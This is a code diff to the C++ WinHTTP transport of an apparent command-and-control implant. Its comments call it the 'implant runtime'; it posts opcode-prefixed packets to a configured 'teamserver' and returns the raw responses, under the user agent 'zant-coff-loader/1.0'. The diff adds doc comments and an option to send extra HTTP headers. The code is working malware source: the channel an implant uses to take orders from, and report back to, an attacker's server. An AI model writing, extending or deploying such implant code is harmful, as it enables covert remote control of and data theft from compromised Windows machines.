@@ -1,3 +1,5 @@
+// Implements the WinHTTP transport used by the implant runtime.
+
 #include "transport.h"
 
 #include <stdexcept>
@@ -12,6 +14,7 @@ namespace zant::runtime {
 
 namespace {
 
+// Converts UTF-8 configuration strings into the UTF-16 form expected by WinHTTP.
 std::wstring utf8_to_wide(const std::string& value) {
     if (value.empty()) {
         return {};
@@ -27,6 +30,7 @@ std::wstring utf8_to_wide(const std::string& value) {
     return wide;
 }
 
+// RAII wrapper so early returns and exceptions still close WinHTTP handles.
 class WinHttpHandle {
 public:
     WinHttpHandle() = default;
@@ -54,6 +58,12 @@ private:
 
 }  // namespace
 
+/**
+ * Parses the configured teamserver URL into WinHTTP connection parts.
+ *
+ * @param config Runtime configuration containing the teamserver URL.
+ * @return None.
+ */
 TransportClient::TransportClient(const Config& config) : timeout_ms_(config.request_timeout_seconds * 1000) {
     URL_COMPONENTS components{};
     components.dwStructSize = sizeof(components);
@@ -80,7 +90,15 @@ TransportClient::TransportClient(const Config& config) : timeout_ms_(config.requ
     secure_ = components.nScheme == INTERNET_SCHEME_HTTPS;
 }
 
-std::vector<std::uint8_t> TransportClient::post_packet(const std::vector<std::uint8_t>& request_body) const {
+/**
+ * Sends a packet over HTTP POST and returns the raw response bytes.
+ *
+ * @param request_body Opcode-prefixed packet bytes.
+ * @return Raw response payload from the teamserver.
+ */
+std::vector<std::uint8_t> TransportClient::post_packet(
+    const std::vector<std::uint8_t>& request_body,
+    const std::wstring& extra_headers) const {
     WinHttpHandle session(WinHttpOpen(L"zant-coff-loader/1.0",
                                       WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                                       WINHTTP_NO_PROXY_NAME,
@@ -109,9 +127,10 @@ std::vector<std::uint8_t> TransportClient::post_packet(const std::vector<std::ui
         throw std::runtime_error("WinHttpOpenRequest failed");
     }
 
-    const wchar_t* headers = L"Content-Type: application/octet-stream\r\n";
+    std::wstring headers = L"Content-Type: application/octet-stream\r\n";
+    headers += extra_headers;
     if (!WinHttpSendRequest(request.get(),
-                            headers,
+                            headers.c_str(),
                             static_cast<DWORD>(-1),
                             request_body.empty() ? WINHTTP_NO_REQUEST_DATA : const_cast<std::uint8_t*>(request_body.data()),
                             static_cast<DWORD>(request_body.size()),
